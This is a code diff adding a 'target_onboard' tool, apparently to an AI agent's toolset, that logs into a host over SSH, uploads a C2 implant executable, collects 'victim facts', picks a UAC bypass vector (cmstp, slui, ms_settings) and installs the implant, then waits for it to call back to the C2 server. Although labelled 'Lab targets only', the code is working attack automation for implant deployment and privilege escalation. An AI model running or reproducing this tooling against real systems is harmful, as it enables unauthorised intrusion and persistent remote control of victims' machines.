@@ -646,6 +646,95 @@ def t_choose_uac_vector(refresh: bool = True, facts: dict | None = None):
     return _uvm.assess(facts)
 
 
+def _local_standalone() -> str:
+    return os.path.abspath(os.path.join(os.path.dirname(__file__), os.pardir,
+                                        "c2_server", "standalone.exe"))
+
+
+@tool("target_onboard", "Full connect-time recon loop over SSH: connect to a "
+      "target host, upload the staged standalone.exe, run '/recon' to collect "
+      "victim facts BEFORE installing, rank UAC vectors with the matrix, then "
+      "execute '/install vector=X' (silent vectors are headless-capable; "
+      "one-click vectors are refused over SSH by design). INSTALLED SOFTWARE "
+      "— destructive. Lab targets only.",
+      {"host": "string", "username": "string", "password": "str, optional",
+       "key_path": "str, optional", "vector": "auto | cmstp | slui | ms_settings "
+       "(default auto = matrix verdict)",
+       "remote_path": "optional override, default C:\\Users\\<username>\\standalone.exe"},
+      destructive=True)
+def t_target_onboard(host: str, username: str, password: str | None = None,
+                     key_path: str | None = None, vector: str = "auto",
+                     remote_path: str | None = None):
+    import json as _json
+    try:
+        import uac_vector_matrix as _uvm
+    except ImportError:
+        from agent import uac_vector_matrix as _uvm
+    sid = f"onboard-{host}"
+    remote = remote_path or f"C:\\Users\\{username}\\standalone.exe"
+
+    steps: dict = {}
+    conn = _send("ssh", {"action": "connect", "session_id": sid, "host": host,
+                         "username": username, "password": password,
+                         "key_path": key_path})
+    steps["connect"] = conn
+    if conn.get("status") != "ok":
+        return {"status": "error", "stage": "connect", "steps": steps}
+
+    try:
+        up = _send("ssh", {"action": "upload", "session_id": sid,
+                           "local_path": _local_standalone(),
+                           "remote_path": remote})
+        steps["upload"] = up
+        if up.get("status") != "ok":
+            return {"status": "error", "stage": "upload", "steps": steps,
+                    "hint": "is c2_server/standalone.exe staged and current?"}
+
+        rec = _send("ssh", {"action": "exec", "session_id": sid,
+                            "command": f'"{remote}" /recon'})
+        steps["recon_exit"] = rec.get("exit_code")
+        out = rec.get("stdout", "")
+        i, j = out.find("{"), out.rfind("}")
+        if i < 0 or j < 0:
+            return {"status": "error", "stage": "recon", "steps": {**steps, "raw": out[:400]}}
+        facts = _json.loads(out[i:j + 1])
+        matrix = _uvm.assess(facts)
+        steps["matrix"] = {"regime": matrix.get("regime"),
+                           "verdict": (matrix.get("verdict") or {}).get("vector"),
+                           "options": [(o["vector"], o["score"]) for o in matrix["options"]]}
+
+        chosen = vector
+        if chosen in ("", "auto"):
+            v = matrix.get("verdict")
+            if not v:
+                return {"status": "no_vector", "steps": steps,
+                        "note": "matrix found no viable/headless vector — install NOT run"}
+            if v.get("human_required"):
+                return {"status": "error", "steps": steps,
+                        "note": f"top vector {v['vector']} needs a human at the console "
+                                f"(one-click) — not possible over SSH; run the installer "
+                                f"interactively or pass vector= explicitly"}
+            chosen = v["vector"]
+        elif chosen == "cmstp":
+            steps["warning"] = ("cmstp over SSH is likely to fail headless unless "
+                                "ConsentPromptBehaviorAdmin=0; explicit request honoured")
+
+        inst = _send("ssh", {"action": "exec", "session_id": sid,
+                             "command": f'"{remote}" /install vector={chosen}',
+                             "timeout": 45})
+        steps["install"] = {"vector": chosen, "exit_code": inst.get("exit_code"),
+                            "stdout": inst.get("stdout", "")[:600],
+                            "stderr": inst.get("stderr", "")[:200]}
+        ok = inst.get("exit_code") == 0
+        return {"status": "ok" if ok else "partial",
+                "steps": steps,
+                "next": "watch the C2 server log for the agent dial-back "
+                        "(Authenticated … role=agent), then verify with "
+                        "recon_target over C2"}
+    finally:
+        _send("ssh", {"action": "disconnect", "session_id": sid})
+
+
 # ──────────────────────────────────────────────────────────────────────
 # Dispatch
 # ──────────────────────────────────────────────────────────────────────
